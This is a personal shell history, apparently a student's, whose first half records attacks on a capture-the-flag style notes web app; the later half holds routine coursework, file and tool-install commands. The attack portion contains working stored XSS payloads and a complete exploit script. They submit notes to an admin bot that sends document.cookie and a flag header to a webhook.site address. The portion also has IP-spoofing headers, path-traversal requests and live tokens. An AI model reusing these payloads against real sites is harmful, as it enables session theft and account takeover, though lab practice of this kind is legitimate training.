+20336	fish	2026-04-25 23:38:55.000000 UTC	# Try FLAG3 via header spoofing
+curl -v "https://69ed1d775cfd77f6380cd2db-8000.gateway.cityinthe.cloud/flag" \
+  -H "X-Forwarded-For: 127.0.0.1" \
+  -H "X-Real-IP: 127.0.0.1"	yaml	yes	0x7f0903a6a8bb
+20336	fish	2026-04-25 23:41:56.000000 UTC	set BASE="https://69ed1d775cfd77f6380cd2db-80.gateway.cityinthe.cloud"
+set TOKEN="<your fresh token>"
+
+# Test what the server actually stores for noscript payload
+curl -s -X POST "$BASE/api/notes" \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TOKEN" \
+  -d '{"title":"test","body":"<noscript><p id=\"</noscript><img src=x onerror=alert(1)>\">"}' \
+  | python3 -c "import sys,json; d=json.load(sys.stdin); print(repr(d['note']['body']))"
+
+# Also test the simpler first-child variant:
+curl -s -X POST "$BASE/api/notes" \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TOKEN" \
+  -d '{"title":"test","body":"<noscript><img src=x onerror=alert(1)></noscript>"}' \
+  | python3 -c "import sys,json; d=json.load(sys.stdin); print(repr(d['note']['body']))"	yaml	yes	0x7f0903a6a989
+20336	fish	2026-04-25 23:49:30.000000 UTC	# The error showed 10.100.0.205 = nginx used X-Real-IP (its own header)
+# Try sending X-Real-IP directly — nginx may pass it if already set
+curl -sv "https://69ed1d775cfd77f6380cd2db-8000.gateway.cityinthe.cloud/flag" \
+  -H "X-Real-IP: 172.16.0.1" 2>&1 | grep -E "X-Flag|error|Forbidden|< "
+
+# Also try with a 172.x LAN address for X-Forwarded-For
+curl -sv "https://69ed1d775cfd77f6380cd2db-8000.gateway.cityinthe.cloud/flag" \
+  -H "X-Forwarded-For: 172.16.0.1" 2>&1 | grep -E "X-Flag|error|Forbidden|< "	yaml	yes	0x7f0903a6acd8
+20336	fish	2026-04-26 15:52:08.000000 UTC	cat ~/Downloads/routerlogin	yaml	yes	0x7f0903a6aef8
+20336	fish	2026-04-26 15:52:12.000000 UTC	cat ~/Downloads/routerlogin.py	yaml	yes	0x7f0903a6af2e
+20336	fish	2026-04-26 16:22:11.000000 UTC	nc services.cityinthe.cloud 31337	yaml	yes	0x7f0903a6af91
+20336	fish	2026-04-26 16:23:04.000000 UTC	python3	yaml	yes	0x7f0903a6afcd
+20336	fish	2026-04-26 20:22:15.000000 UTC	cd NCL	yaml	yes	0x7f0903a6afef
+20336	fish	2026-04-26 20:26:44.000000 UTC	# Access legacy backend directly on port 3001 with spoofed LAN IP
+curl -v "https://69ed1d775cfd77f6380cd2db-3001.gateway.cityinthe.cloud/flag" \
+  -H "X-Forwarded-For: 127.0.0.1" \
+  -H "X-Real-IP: 127.0.0.1" \
+  2>&1 | grep -E "X-Flag|error|Forbidden"	yaml	yes	0x7f0903a6b023
+20336	fish	2026-04-26 20:28:45.000000 UTC	python3 -c "
+import requests, json
+BASE = 'https://69ed1d775cfd77f6380cd2db-80.gateway.cityinthe.cloud'
+TOKEN = 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3Rlcjk5eCIsImlhdCI6MTc3NzE2MDY3OH0.kU3cNGGLersfW73ajz_shtP9bAPbQfpPd6L_FbS4MR0'
+payload = '<noscript><p id=\"</noscript><img src=x onerror=alert(1)>\">'
+r = requests.post(f'{BASE}/api/notes', 
+    headers={'Authorization': f'Bearer {TOKEN}', 'Content-Type': 'application/json'},
+    data=json.dumps({'title':'noscript-test','body':payload}))
+print(r.json()['note']['body'])
+"	yaml	yes	0x7f0903a6b141
+20336	fish	2026-04-26 20:44:01.000000 UTC	set BASE="https://69ed1d775cfd77f6380cd2db-80.gateway.cityinthe.cloud"	yaml	yes	0x7f0903a6b389
+20336	fish	2026-04-26 20:44:10.000000 UTC	set BASE "https://69ed1d775cfd77f6380cd2db-80.gateway.cityinthe.cloud"	yaml	yes	0x7f0903a6b3ea
+20336	fish	2026-04-26 20:44:14.000000 UTC	curl -s -X POST "$BASE/api/login" \
+  -H "Content-Type: application/json" \
+  -d '{"username":"exploit999","password":"letmein"}'	yaml	yes	0x7f0903a6b44b
+20336	fish	2026-04-26 20:46:54.000000 UTC	
+
+set BASE "https://69ed1d775cfd77f6380cd2db-80.gateway.cityinthe.cloud"
+set TOKEN "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImV4cGxvaXQ5OTkiLCJpYXQiOjE3NzcyMzYyNTR9.w6pB0k_bP8gLvhgjH4jR9ocsEiIfTWaMrZn2gU4h7Kw"
+set WEBHOOK "https://webhook.site/171140a2-8124-459b-b8b6-d22ae96a7374"
+
+curl -s -X POST "$BASE/api/notes" \
+  -H "Authorization: Bearer $TOKEN" \
+  -H "Content-Type: application/json" \
+  -d "{\"title\":\"<script>document.location='$WEBHOOK?c='+document.cookie</script>\",\"body\":\"x\"}"	yaml	yes	0x7f0903a6b4eb
+20336	fish	2026-04-26 20:53:50.000000 UTC	rm exp.sh	yaml	yes	0x7f0903a6b71a
+20336	fish	2026-04-26 20:53:51.000000 UTC	vim exp.sh	yaml	yes	0x7f0903a6b754
+20336	fish	2026-04-26 20:53:54.000000 UTC	chmod +x exp.sh	yaml	yes	0x7f0903a6b779
+20336	fish	2026-04-26 20:53:56.000000 UTC	./exp.sh	yaml	yes	0x7f0903a6b7b9
+20336	fish	2026-04-26 22:16:51.000000 UTC	unzip moderntechstack.zip -d /tmp/mtstack
+cat /tmp/mtstack/nginx.conf 2>/dev/null || find /tmp/mtstack -name "*.conf" -exec cat {} \;
+cat /tmp/mtstack/docker-compose.yml 2>/dev/null || find /tmp/mtstack -name "docker-compose*" -exec cat {} \;	yaml	yes	0x7f0903a6b7dc
+20336	fish	2026-04-26 22:17:20.000000 UTC	unzip modern-tech-stack.zip -d /tmp/mtstack
+cat /tmp/mtstack/nginx.conf 2>/dev/null || find /tmp/mtstack -name "*.conf" -exec cat {} \;
+cat /tmp/mtstack/docker-compose.yml 2>/dev/null || find /tmp/mtstack -name "docker-compose*" -exec cat {} \;	yaml	yes	0x7f0903a6b8ed
+20336	fish	2026-04-26 23:19:18.000000 UTC	set BASE "https://69ed1d775cfd77f6380cd2db-80.gateway.cityinthe.cloud"
+
+# Register (ignore error if already exists)
+curl -s -X POST "$BASE/api/register" \
+  -H "Content-Type: application/json" \
+  -d '{"username":"ctfpwn1","password":"pwn123"}'
+
+# Login and save token
+set TOKEN (curl -s -X POST "$BASE/api/login" \
+  -H "Content-Type: application/json" \
+  -d '{"username":"ctfpwn1","password":"pwn123"}' \
+  | python3 -c "import sys,json; print(json.load(sys.stdin)['token'])")
+
+echo "Token: $TOKEN"	yaml	yes	0x7f0903a6ba25
+20336	fish	2026-04-26 23:19:46.000000 UTC	set BODY '<noscript><p title="<\/noscript><img src=x onerror=fetch(`//webhook.site/171140a2-8124-459b-b8b6-d22ae96a7374?flag=`+document.cookie)>"></p></noscript>'
+
+set NOTE (curl -s -X POST "$BASE/api/notes" \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TOKEN" \
+  --data-raw (echo '{}' | python3 -c "
+import sys, json
+payload = {
+  'title': \"\$'\",
+  'body': '<noscript><p title=\"<\\/noscript><img src=x onerror=fetch(\`//webhook.site/171140a2-8124-459b-b8b6-d22ae96a7374?flag=\`+document.cookie)>\"></p></noscript>'
+}
+print(json.dumps(payload))
+"))
+
+echo "Note response: $NOTE"
+set NOTE_ID (echo "$NOTE" | python3 -c "import sys,json; print(json.load(sys.stdin)['note']['id'])")
+echo "Note ID: $NOTE_ID"	yaml	yes	0x7f0903a6bc47
+20336	fish	2026-04-26 23:19:56.000000 UTC	curl -s "$BASE/api/notes/$NOTE_ID/view" | tail -20	yaml	yes	0x7f0903a6bf5b
+20336	fish	2026-04-26 23:20:11.000000 UTC	curl -X POST "$BASE/report/" \
+  --data-urlencode "url=http://localhost/api/notes/$NOTE_ID/view" \
+  --no-buffer -v 2>&1 | grep "data:"	yaml	yes	0x7f0903a6bfa8
+20336	fish	2026-04-26 23:26:48.000000 UTC	curl -s "https://69ed1d775cfd77f6380cd2db-80.gateway.cityinthe.cloud/api/notes/$NOTE_ID/view"	yaml	yes	0x7f0903a6c04e
+20336	fish	2026-04-26 23:27:16.000000 UTC	curl -X POST "https://69ed1d775cfd77f6380cd2db-80.gateway.cityinthe.cloud/report/" \
+  --data-urlencode "url=http://localhost/api/notes/$NOTE_ID/view" \
+  --no-buffer 2>&1 | grep "data:"	yaml	yes	0x7f0903a6c0c6
+20336	fish	2026-04-27 00:16:10.000000 UTC	set BASE "https://69ed1d775cfd77f6380cd2db-80.gateway.cityinthe.cloud"
+set TOKEN (curl -s -X POST "$BASE/api/login" -H "Content-Type: application/json" -d '{"username":"ctfpwn1","password":"pwn123"}' | python3 -c "import sys,json; print(json.load(sys.stdin)['token'])")	yaml	yes	0x7f0903a6c19f
+20336	fish	2026-04-27 00:16:15.000000 UTC	set R (curl -s -X POST "$BASE/api/notes" -H "Content-Type: application/json" -H "Authorization: Bearer $TOKEN" -d '{"title":"$'"'"'","body":"<svg><image href=\"//webhook.site/171140a2-8124-459b-b8b6-d22ae96a7374?a1=svgimage\"></image></svg>"}')
+set ID (echo $R | python3 -c "import sys,json; print(json.load(sys.stdin)['note']['id'])")
+curl -s -X POST "$BASE/report/" --data-urlencode "url=http://localhost/api/notes/$ID/view" --no-buffer | grep "data:"	yaml	yes	0x7f0903a6c2c8
+20336	fish	2026-04-27 00:16:54.000000 UTC	set R (curl -s -X POST "$BASE/api/notes" -H "Content-Type: application/json" -H "Authorization: Bearer $TOKEN" -d '{"title":"$'"'"'","body":"<noscript><p title=\"<\\/noscript><img src=x onerror=window.location=String.fromCharCode(47,47)+\u0027webhook.site/171140a2-8124-459b-b8b6-d22ae96a7374?h1=\u0027+document.cookie>\"></p></noscript>"}')
+set ID (echo $R | python3 -c "import sys,json; print(json.load(sys.stdin)['note']['id'])")
+curl -s "$BASE/api/notes/$ID/view" | grep -o 'noscript.*onerror[^"]*' | head -3
+curl -s -X POST "$BASE/report/" --data-urlencode "url=http://localhost/api/notes/$ID/view" --no-buffer | grep "data:"	yaml	yes	0x7f0903a6c4ac
+20336	fish	2026-04-27 00:18:05.000000 UTC	set R (curl -s -X POST "$BASE/api/notes" -H "Content-Type: application/json" -H "Authorization: Bearer $TOKEN" -d '{"title":"$'"'"'","body":"<textarea></textarea><script>window.location=\"//webhook.site/171140a2-8124-459b-b8b6-d22ae96a7374?c2=\"+document.cookie</script>"}')
+set ID (echo $R | python3 -c "import sys,json; print(json.load(sys.stdin)['note']['id'])")
+curl -s "$BASE/api/notes/$ID/view" | grep -o "script.*cookie" | head -3
+curl -s -X POST "$BASE/report/" --data-urlencode "url=http://localhost/api/notes/$ID/view" --no-buffer | grep "data:"	yaml	yes	0x7f0903a6c746
+20336	fish	2026-04-27 00:18:39.000000 UTC	set R (curl -s -X POST "$BASE/api/notes" -H "Content-Type: application/json" -H "Authorization: Bearer $TOKEN" -d '{"title":"$'"'"'","body":"<form method=GET action=\"//webhook.site/171140a2-8124-459b-b8b6-d22ae96a7374\"><input name=cookietest value=hit><input type=submit autofocus></form>"}')
+set ID (echo $R | python3 -c "import sys,json; print(json.load(sys.stdin)['note']['id'])")
+curl -s -X POST "$BASE/report/" --data-urlencode "url=http://localhost/api/notes/$ID/view" --no-buffer | grep "data:"	yaml	yes	0x7f0903a6c991
+20336	fish	2026-04-27 00:31:13.000000 UTC	set R (curl -s -X POST "$BASE/api/notes" \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TOKEN" \
+  -d '{"title":"<img src=\"x\" alt=\"$'"'"'\">","body":"\" onerror=\"var f=document.createElement('"'"'form'"'"');f.method='"'"'GET'"'"';f.action='"'"'http://localhost:8000/static/..%2Fflag'"'"';document.body.appendChild(f);f.submit()\" data-x=\""}')
+
+set ID9 (echo $R | python3 -c "import sys,json; print(json.load(sys.stdin)['note']['id'])")
+echo "Q9 Note ID: $ID9"	yaml	yes	0x7f0903a6cba7
+20336	fish	2026-04-27 00:31:38.000000 UTC	curl -sv "https://69ed1d775cfd77f6380cd2db-8000.gateway.cityinthe.cloud/static/..%2Fflag" 2>&1 | grep -i "x-flag\|x-cache"	yaml	yes	0x7f0903a6cdbb
+20336	fish	2026-04-27 00:33:04.000000 UTC	set BASE "https://69ed1d775cfd77f6380cd2db-80.gateway.cityinthe.cloud"
+
+# Create the note
+set R (curl -s -X POST "$BASE/api/notes" \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TOKEN" \
+  -d '{"title":"<img src=\"x\" alt=\"$'"'"'\">","body":"\" onerror=\"window.location.href='"'"'https://webhook.site/171140a2-8124-459b-b8b6-d22ae96a7374/?c='"'"'+document.cookie\" data-x=\""}')
+
+echo $R
+
+set ID (echo $R | python3 -c "import sys,json; print(json.load(sys.stdin)['note']['id'])")
+echo "Note ID: $ID"
+
+# Verify the note renders correctly (look for onerror in the output)
+echo "--- Checking rendered HTML ---"
+curl -s "$BASE/api/notes/$ID/view" | grep -o 'onerror[^>]*'
+
+# Submit to bot
+echo "--- Submitting to bot ---"
+curl -X POST "$BASE/report/" \
+  --data-urlencode "url=http://localhost/api/notes/$ID/view" \
+  --no-buffer 2>&1 | grep "data:"	yaml	yes	0x7f0903a6ce51
+20336	fish	2026-04-27 00:43:11.000000 UTC	#!/usr/bin/env fish
+
+set BASE "https://69ed1d775cfd77f6380cd2db-80.gateway.cityinthe.cloud"
+set WEBHOOK "https://webhook.site/171140a2-8124-459b-b8b6-d22ae96a7374"
+
+# Login
+echo "=== Logging in ==="
+set TOKEN (curl -s -X POST "$BASE/api/login" \
+  -H "Content-Type: application/json" \
+  -d '{"username":"ctfpwn1","password":"pwn123"}' \
+  | python3 -c "import sys,json; print(json.load(sys.stdin).get('token','FAILED'))")
+
+if test "$TOKEN" = "FAILED"
+echo "Login failed, trying to register first..."
+curl -s -X POST "$BASE/api/register" \
+    -H "Content-Type: application/json" \
+    -d '{"username":"ctfpwn1","password":"pwn123"}'
+set TOKEN (curl -s -X POST "$BASE/api/login" \
+    -H "Content-Type: application/json" \
+    -d '{"username":"ctfpwn1","password":"pwn123"}' \
+    | python3 -c "import sys,json; print(json.load(sys.stdin).get('token','FAILED'))")
+end
+
+echo "Token: "(string sub -l 30 $TOKEN)"..."
+
+# Build the payload - user's suggested path traversal fetch
+# fetch('/api/notes/..%2f..%2fflag') stays same-origin on port 80
+# The ..%2f..%2f might traverse past /api/notes/ to reach /flag
+set BODY "\" onerror=\"fetch('/api/notes/..%2f..%2fflag').then(r=>r.headers.get('x-flag')).then(f=>window.location.href='$WEBHOOK/?flag='+f)\" data-x=\""
+set TITLE "<img src=\"x\" alt=\"\$'\">"
+
+echo ""
+echo "=== Creating note ==="
+set PAYLOAD (python3 -c "
+import json
+print(json.dumps({'title': '$TITLE', 'body': '$BODY'}))
+")
+
+set R (curl -s -X POST "$BASE/api/notes" \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TOKEN" \
+  -d $PAYLOAD)
+
+echo "Response: $R"
+set ID (echo $R | python3 -c "import sys,json; print(json.load(sys.stdin)['note']['id'])")
+echo "Note ID: $ID"
+
+# Check what the rendered HTML looks like
+echo ""
+echo "=== Rendered HTML (relevant lines) ==="
+curl -s "$BASE/api/notes/$ID/view" | grep -E "onerror|fetch|flag" | head -5
+
+# Submit to bot
+echo ""
+echo "=== Submitting to bot ==="
+curl -X POST "$BASE/report/" \
+  --data-urlencode "url=http://localhost/api/notes/$ID/view" \
+  --no-buffer 2>&1 | grep "data:"
+
+echo ""
+echo "=== Done. Check webhook: $WEBHOOK ==="	yaml	yes	0x7f0903a6d1f5
+20336	fish	2026-04-27 00:49:05.000000 UTC	set R (curl -s -X POST "$BASE/api/notes" \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TOKEN" \
+  -d '{"title":"<img src=\"x\" alt=\"$'"'"'\">","body":"\" onerror=\"window.location.href='"'"'http://localhost:8000/static/..%252Fflag'"'"'\" data-x=\""}')
+
+set ID9 (echo $R | python3 -c "import sys,json; print(json.load(sys.stdin)['note']['id'])")
+echo "Q9 Note ID: $ID9"	yaml	yes	0x7f0903a6daa5
+20336	fish	2026-04-27 00:49:09.000000 UTC	curl -X POST "$BASE/report/" \
+  --data-urlencode "url=http://localhost/api/notes/$ID9/view" \
+  --no-buffer 2>&1 | grep "data:"	yaml	yes	0x7f0903a6dc5b
+20336	fish	2026-04-27 00:49:35.000000 UTC	curl -sv "https://69ed1d775cfd77f6380cd2db-8000.gateway.cityinthe.cloud/static/..%252Fflag" 2>&1 | grep -i "x-flag\|x-cache\|flag"	yaml	yes	0x7f0903a6dcfa
+20336	fish	2026-04-27 16:30:38.000000 UTC	mkdir finalCyberSubmut	yaml	yes	0x7f0903a6dd99
+20336	fish	2026-04-27 16:32:56.000000 UTC	cd finalCyberSubmut/	yaml	yes	0x7f0903a6ddca
+20336	fish	2026-04-27 16:33:16.000000 UTC	vim cProg.c	yaml	yes	0x7f0903a6de1a
+20336	fish	2026-04-27 16:34:52.000000 UTC	gcc cProg.c -o c_program	yaml	yes	0x7f0903a6de40
+20336	fish	2026-04-27 16:34:54.000000 UTC	./c_program	yaml	yes	0x7f0903a6de8a
+20336	fish	2026-04-27 16:35:02.000000 UTC	./c_program 3	yaml	yes	0x7f0903a6deb0
+20336	fish	2026-04-27 16:35:31.000000 UTC	gcc --help	yaml	yes	0x7f0903a6ded8
+20336	fish	2026-04-27 16:36:22.000000 UTC	gcc -g cProg.c -o cProgDebug	yaml	yes	0x7f0903a6defd
+20336	fish	2026-04-27 16:36:52.000000 UTC	vim compile_lines.txt	yaml	yes	0x7f0903a6df4b
+20336	fish	2026-04-27 16:37:21.000000 UTC	cat compile_lines.txt	yaml	yes	0x7f0903a6df7b
+20336	fish	2026-04-27 16:38:37.000000 UTC	objdump c_program	yaml	yes	0x7f0903a6dfcc
+20336	fish	2026-04-27 16:38:42.000000 UTC	objdump -d c_program	yaml	yes	0x7f0903a6e011
+20336	fish	2026-04-27 16:39:01.000000 UTC	objdump -d c_program > no_debug_disass.txt	yaml	yes	0x7f0903a6e059
+20336	fish	2026-04-27 16:39:18.000000 UTC	objdump -d cProgDebug > debug_disass.txt	yaml	yes	0x7f0903a6e0b7
+20336	fish	2026-04-27 16:39:32.000000 UTC	vim obj_dump_commands.txt	yaml	yes	0x7f0903a6e114
+20336	fish	2026-04-27 17:01:08.000000 UTC	vim writeup.txt	yaml	yes	0x7f0903a6e148
+20336	fish	2026-04-27 17:03:21.000000 UTC	rm writeup.txt	yaml	yes	0x7f0903a6e172
+20336	fish	2026-04-27 17:03:39.000000 UTC	mv --help	yaml	yes	0x7f0903a6e1b6
+20336	fish	2026-04-27 17:03:50.000000 UTC	mv finalCyberSubmut/ task1	yaml	yes	0x7f0903a6e1da
+20336	fish	2026-04-27 17:07:22.000000 UTC	zip task1/	yaml	yes	0x7f0903a6e230
+20336	fish	2026-04-27 17:07:27.000000 UTC	zip --help	yaml	yes	0x7f0903a6e26b
+20336	fish	2026-04-27 17:07:51.000000 UTC	zip -r task1/	yaml	yes	0x7f0903a6e290
+20336	fish	2026-04-27 17:13:41.000000 UTC	zip -r task1.zip task1/	yaml	yes	0x7f0903a6e2ce
+20336	fish	2026-04-27 17:13:48.000000 UTC	mkdir task2	yaml	yes	0x7f0903a6e316
+20336	fish	2026-04-27 17:13:49.000000 UTC	cd task	yaml	yes	0x7f0903a6e33c
+20336	fish	2026-04-27 17:13:55.000000 UTC	cd task2	yaml	yes	0x7f0903a6e35e
+20336	fish	2026-04-27 17:31:43.000000 UTC	mv ../task2_artifacts.zip ./	yaml	yes	0x7f0903a6e396
+20336	fish	2026-04-27 17:31:47.000000 UTC	unzip task2_artifacts.zip	yaml	yes	0x7f0903a6e3fc
+20336	fish	2026-04-27 17:31:54.000000 UTC	cd task2_artifacts/	yaml	yes	0x7f0903a6e453
+20336	fish	2026-04-27 17:32:34.000000 UTC	rm task2_artifacts.zip	yaml	yes	0x7f0903a6e4a1
+20336	fish	2026-04-27 17:32:48.000000 UTC	mv ../lastname_firstname_task2.pdf ./	yaml	yes	0x7f0903a6e4f5
+20336	fish	2026-04-27 17:32:53.000000 UTC	open lastname_firstname_task2.pdf	yaml	yes	0x7f0903a6e56d
+20336	fish	2026-04-27 17:33:14.000000 UTC	zip -r task2.zip task2	yaml	yes	0x7f0903a6e5d5
+20336	fish	2026-04-27 17:33:49.000000 UTC	autposy	yaml	yes	0x7f0903a6e61b
+20336	fish	2026-04-27 17:34:18.000000 UTC	sudo snap install autposy	yaml	yes	0x7f0903a6e63d
+20336	fish	2026-04-27 17:34:34.000000 UTC	sudo snap install autoposy	yaml	yes	0x7f0903a6e685
+20336	fish	2026-04-27 17:34:38.000000 UTC	sudo snap install autopsy	yaml	yes	0x7f0903a6e6ce
+20336	fish	2026-04-27 17:36:33.000000 UTC	autopsy	yaml	yes	0x7f0903a6e716
+20336	fish	2026-04-27 17:40:33.000000 UTC	7z BelkaDay_SUSPECT_LAPTOP.7z	yaml	yes	0x7f0903a6e738
+20336	fish	2026-04-27 17:40:55.000000 UTC	7z x BelkaDay_SUSPECT_LAPTOP.7z	yaml	yes	0x7f0903a6e79a
+20336	fish	2026-04-27 17:42:42.000000 UTC	cat SUSPECT.E0	yaml	yes	0x7f0903a6e7fe
+20336	fish	2026-04-27 17:49:04.000000 UTC	cat SUSPECT.E01.txt	yaml	yes	0x7f0903a6e827
+20336	fish	2026-04-27 18:01:08.000000 UTC	mkdir task3	yaml	yes	0x7f0903a6e874
+20336	fish	2026-04-27 18:01:12.000000 UTC	cd task3	yaml	yes	0x7f0903a6e89a
+20336	fish	2026-04-27 18:01:17.000000 UTC	vim task3Writeup.txt	yaml	yes	0x7f0903a6e8d2
+20336	fish	2026-04-27 18:03:11.000000 UTC	zip -r task3.zip task3/	yaml	yes	0x7f0903a6e901
+20336	fish	2026-04-27 18:06:42.000000 UTC	python	yaml	yes	0x7f0903a6e949
+20336	fish	2026-04-27 18:11:52.000000 UTC	exit	yaml	yes	0x7f0903a6e96a
+20336	fish	2026-04-28 18:45:41.000000 UTC	git clone https://github.com/braidena/networksFinalProject.git	yaml	yes	0x7f0903a6e989
+20336	fish	2026-04-28 18:48:23.000000 UTC	python3 tcp.py --hlep	yaml	yes	0x7f0903a6e9e2
+20336	fish	2026-04-28 18:48:25.000000 UTC	python3 tcp.py --help	yaml	yes	0x7f0903a6ea28
+20336	fish	2026-04-28 18:48:45.000000 UTC	python3 tcp.py ssthresh=slow-start	yaml	yes	0x7f0903a6ea6e
+20336	fish	2026-04-28 18:48:48.000000 UTC	python3 tcp.py ssthresh=slow-start 5	yaml	yes	0x7f0903a6eac1
+20336	fish	2026-04-28 18:50:15.000000 UTC	vim tcp.py	yaml	yes	0x7f0903a6eb16
+20336	fish	2026-04-28 18:51:19.000000 UTC	git commit -m "Code"	yaml	yes	0x7f0903a6eb3b
+20336	fish	2026-05-04 14:24:50.000000 UTC	mv IMG_2010.jpeg ./STAFF PHOTO-BRAIDEN AMES	yaml	yes	0x7f0903a6eb6a
+20336	fish	2026-05-04 14:25:06.000000 UTC	mv IMG_2010.jpeg ./STAFF_PHOTO-BRAIDEN_AMES	yaml	yes	0x7f0903a6ebcd
+20336	fish	2026-05-04 20:00:42.000000 UTC	open 80	yaml	yes	0x7f0903a6ec30
+20336	fish	2026-05-04 20:00:44.000000 UTC	open 80-compressed.pdf	yaml	yes	0x7f0903a6ec52
+20336	fish	2026-05-04 20:55:15.000000 UTC	cp ../Repos/networksFinalProject/tcp.py ./	yaml	yes	0x7f0903a6eca4
+20336	fish	2026-05-04 20:55:24.000000 UTC	zip code_report.pdf technical_report.pdf tcp.py	yaml	yes	0x7f0903a6ed26
+20336	fish	2026-05-04 20:55:33.000000 UTC	zip code_report.pdf technical_report.pdf tcp.py ./	yaml	yes	0x7f0903a6edb7
+20336	fish	2026-05-04 20:56:12.000000 UTC	mkdir networksFinal	yaml	yes	0x7f0903a6ee54
+20336	fish	2026-05-04 20:56:45.000000 UTC	mv code_report.pdf tcp.py technical_report.pdf networksFinal/	yaml	yes	0x7f0903a6ee82
+20336	fish	2026-05-04 20:56:54.000000 UTC	zip -r networksFinal.zip networksFinal/	yaml	yes	0x7f0903a6ef36
+20336	fish	2026-05-04 20:57:31.000000 UTC	mv networksFinal.zip TheBrodables.zip	yaml	yes	0x7f0903a6ef96
+20336	fish	2026-05-04 20:59:11.000000 UTC	rm -rf networksFinal/ TheBrodables.zip	yaml	yes	0x7f0903a6eff7
+20336	fish	2026-05-04 21:11:12.000000 UTC	python3 ../Repos/networksFinalProject/tcp.py	yaml	yes	0x7f0903a6f06d
+20336	fish	2026-05-04 21:11:42.000000 UTC	cd networksFinalProject/	yaml	yes	0x7f0903a6f0e8
+20336	fish	2026-05-04 21:11:49.000000 UTC	python3 tcp.py	yaml	yes	0x7f0903a6f140
+20336	fish	2026-05-04 21:12:18.000000 UTC	cd ../Downloads/	yaml	yes	0x7f0903a6f17f
+20336	fish	2026-05-04 21:12:25.000000 UTC	zip TheBrodables.zip technical_report.pdf code_report.pdf ../Repos/networksFinalProject/tcp.py	yaml	yes	0x7f0903a6f1c7
+20336	fish	2026-05-22 17:23:20.000000 UTC	rm -rf *.pdf	yaml	yes	0x7f0903a6f2a5
+20336	fish	2026-05-22 17:23:35.000000 UTC	mv Downloads/myLinkExportedData-2026-05-22-01-23-26.json ./	yaml	yes	0x7f0903a6f2cc
+20336	fish	2026-05-22 17:24:14.000000 UTC	mv Downloads/MyLINK-trackingnumber ./	yaml	yes	0x7f0903a6f370
+20336	fish	2026-07-05 20:11:25.000000 UTC	sudo dnf update	yaml	yes	0x7f0903a6f3e8
+20336	fish	2026-07-05 20:23:20.000000 UTC	cat myLinkExportedData-2026-05-22-01-23-26.json	yaml	yes	0x7f0903a6f412
+20336	fish	2026-07-05 20:23:26.000000 UTC	cat Downloads/	yaml	yes	0x7f0903a6f497
+20336	fish	2026-07-05 20:23:35.000000 UTC	open braidenWIPResume.pdf	yaml	yes	0x7f0903a6f4da
+20336	fish	2026-07-05 20:24:29.000000 UTC	rm braidenWIPResume.pdf	yaml	yes	0x7f0903a6f532
+20336	fish	2026-08-15 14:52:04.000000 UTC	mv braidenWIPResume-3.pdf braiden_ames_resume.pdf	yaml	yes	0x7f0903a6f588
+20336	fish	2026-08-15 14:52:13.000000 UTC	rm braidenWIP*	yaml	yes	0x7f0903a6f5fa
+20336	fish	2026-08-15 14:52:20.000000 UTC	rm Answers.md	yaml	yes	0x7f0903a6f623
+20336	fish	2026-08-15 14:53:13.000000 UTC	mv 'Endorsements Mentions Spéciales Anotaciones.pdf' passport.pdf	yaml	yes	0x7f0903a6f665
+20336	fish	2026-08-15 14:57:30.000000 UTC	open braiden_ames_resume.pdf	yaml	yes	0x7f0903a6f706
+20336	fish	2026-08-15 14:57:54.000000 UTC	rm myLinkExportedData-2026-08-12-10-07-43.json	yaml	yes	0x7f0903a6f764
+20336	fish	2026-08-15 15:09:25.000000 UTC	cat myLinkExportedData-2026-08-15-10-57-43.json MyLINK-trackingnumber	yaml	yes	0x7f0903a6f7e8
+20336	fish	2026-08-18 13:23:44.000000 UTC	sudo dnf install autopsy	yaml	yes	0x7f0903a6f89f
+20336	fish	2026-08-18 13:37:11.000000 UTC	/bin/sh	yaml	yes	0x7f0903a6f8d2
+20336	fish	2026-08-18 13:39:48.000000 UTC	dconf write /org/gnome/Ptyxis/Profiles/$(dconf read /org/gnome/Ptyxis/default-profile-uuid | tr -d "'")/opacity 0.85	yaml	yes	0x7f0903a6f8f4
+20336	fish	2026-08-18 13:40:28.000000 UTC	dconf write /org/gnome/Ptyxis/Profiles/$(dconf read /org/gnome/Ptyxis/default-profile-uuid | tr -d "'")/opacity 1	yaml	yes	0x7f0903a6f983
+20336	fish	2026-08-18 13:40:33.000000 UTC	dconf write /org/gnome/Ptyxis/Profiles/$(dconf read /org/gnome/Ptyxis/default-profile-uuid | tr -d "'")/opacity 0.95	yaml	yes	0x7f0903a6fa0f
+20336	fish	2026-08-18 13:41:33.000000 UTC	dconf write /org/gnome/Ptyxis/Profiles/$(dconf read /org/gnome/Ptyxis/default-profile-uuid | tr -d "'")/opacity 0.9	yaml	yes	0x7f0903a6fa9e
+20336	fish	2026-08-18 13:46:42.000000 UTC	pip install --upgrade pip	yaml	yes	0x7f0903a6fb2c
+20336	fish	2026-08-18 13:46:48.000000 UTC	pip3 install volatility3	yaml	yes	0x7f0903a6fb60
+20336	fish	2026-08-18 14:05:14.000000 UTC	sudo dnf install frida	yaml	yes	0x7f0903a6fb93
+20336	fish	2026-08-18 14:05:26.000000 UTC	sudo dnf install inetsim	yaml	yes	0x7f0903a6fbc4
+20336	fish	2026-08-19 17:36:38.000000 UTC	curl -fsSL https://claude.ai/install.sh | bash	yaml	yes	0x7f0903a6fbf7
+20336	fish	2026-08-19 17:37:44.000000 UTC	echo 'export PATH="$HOME/.local/bin:$PATH"' >> ~/.config/fish/config.fish && source ~/.config/fish/config.fish	yaml	yes	0x7f0903a6fc40
+20336	fish	2026-08-19 17:41:10.000000 UTC	which claud	yaml	yes	0x7f0903a6fcc9
+20336	fish	2026-08-19 17:41:12.000000 UTC	which claude	yaml	yes	0x7f0903a6fcef
+20336	fish	2026-08-19 19:33:21.000000 UTC	binwalk US.MULT.USW_16_POE_7.5.10+17129.260731.1235.bin	yaml	yes	0x7f0903a6fd16
+20336	fish	2026-08-20 13:35:40.000000 UTC	git clone https://github.com/papichulo16/rootview.git	yaml	yes	0x7f0903a6fda7
